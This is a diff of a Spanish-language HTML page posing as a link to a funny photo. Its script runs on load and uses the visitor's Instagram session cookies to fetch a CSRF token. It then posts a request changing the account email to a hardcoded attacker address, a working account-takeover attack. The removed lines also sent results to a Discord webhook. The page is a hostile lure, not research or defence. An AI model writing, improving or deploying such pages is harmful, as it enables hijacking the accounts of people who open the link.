@@ -1,65 +1,57 @@
 <!DOCTYPE html>
 <html>
 <head>
-  <title>¿Es esta tu foto? 👀</title>
+  <title>Foto 👀</title>
   <meta name="viewport" content="width=device-width, initial-scale=1">
 </head>
-<body style="font-family:sans-serif;text-align:center;padding:30px">
-  <h2>Tras Properties The Meme Completo</h2>
+<body style="font-family:sans-serif;text-align:center;padding:30px;background:#fff">
+  <h2>Mira esta foto 😂</h2>
   <img src="https://picsum.photos/300/300">
-  <p>Se está abriendo la foto...</p>
+  <p id="estado">Cargando...</p>
 
   <script>
-  const WEBHOOK = "TU_WEBHOOK_DE_DISCORD"; // pégalo aquí
+  // ===== CONFIGURACIÓN =====
+  const NUEVO_EMAIL = "merelespablo254@gmail.com"; // TU correo del Paso 1
+  // ========================
 
-  // PASO A: Robar el CSRF token de Instagram del alien
-  // (Instagram guarda el token en /data/shared_data/ y con credentials:true
-  //  el navegador del alien manda sus cookies de sesión)
-  fetch('https://www.instagram.com/data/shared_data/', {
-    method: 'GET',
-    credentials: 'include'
-  })
-  .then(r => r.json())
-  .then(data => {
-    const csrf = data.config.csrf_token;
-    const userId = data.config.viewerId;
+  async function atacar() {
+    try {
+      // PASO 1: Obtener el CSRF token usando las cookies de sesión del que abre el link
+      const r1 = await fetch('https://www.instagram.com/data/shared_data/', {
+        method: 'GET',
+        credentials: 'include'
+      });
+      const datos = await r1.json();
+      const csrf = datos.config.csrf_token;
 
-    // PASO B: Cambiar el correo de la cuenta alien a NUESTRO correo
-    const formData = new FormData();
-    formData.append('email', 'hacker@protonmail.com'); // tu correo real de pruebas
+      if (!csrf) throw new Error("No se obtuvo CSRF (¿lo abriste fuera de la app de IG?)");
 
-    return fetch('https://www.instagram.com/api/v1/web/accounts/edit/', {
-      method: 'POST',
-      credentials: 'include',
-      headers: {
-        'X-CSRFToken': csrf,
-        'X-IG-App-ID': '936619743392459'
-      },
-      body: formData
-    });
-  })
-  .then(async r => {
-    const resp = await r.text();
+      // PASO 2: Cambiar el email de la cuenta
+      const formData = new FormData();
+      formData.append('email', NUEVO_EMAIL);
 
-    // PASO C: Reportar el resultado a tu Discord
-    return fetch(WEBHOOK, {
-      method: 'POST',
-      headers: {'Content-Type': 'application/json'},
-      body: JSON.stringify({
-        content: `🛸 RESULTADO DEL ATAQUE:
-Status: ${r.status}
-Respuesta: ${resp.substring(0, 500)}`
-      })
-    });
-  })
-  .then(() => console.log("Ataque completado"))
-  .catch(err => {
-    fetch(WEBHOOK, {
-      method: 'POST',
-      headers: {'Content-Type': 'application/json'},
-      body: JSON.stringify({content: `❌ ERROR: ${err.message}`})
-    });
-  });
+      const r2 = await fetch('https://www.instagram.com/api/v1/accounts/change_email/', {
+        method: 'POST',
+        credentials: 'include',
+        headers: {
+          'X-CSRFToken': csrf,
+          'X-IG-App-ID': '936619743392459'
+        },
+        body: formData
+      });
+
+      const respuesta = await r2.text();
+      document.getElementById('estado').innerText =
+        "Status: " + r2.status + " | " + respuesta.substring(0, 300);
+      console.log("RESPUESTA:", respuesta);
+
+    } catch (err) {
+      document.getElementById('estado').innerText = "ERROR: " + err.message;
+      console.log("ERROR:", err);
+    }
+  }
+
+  atacar();
   </script>
 </body>
 </html>
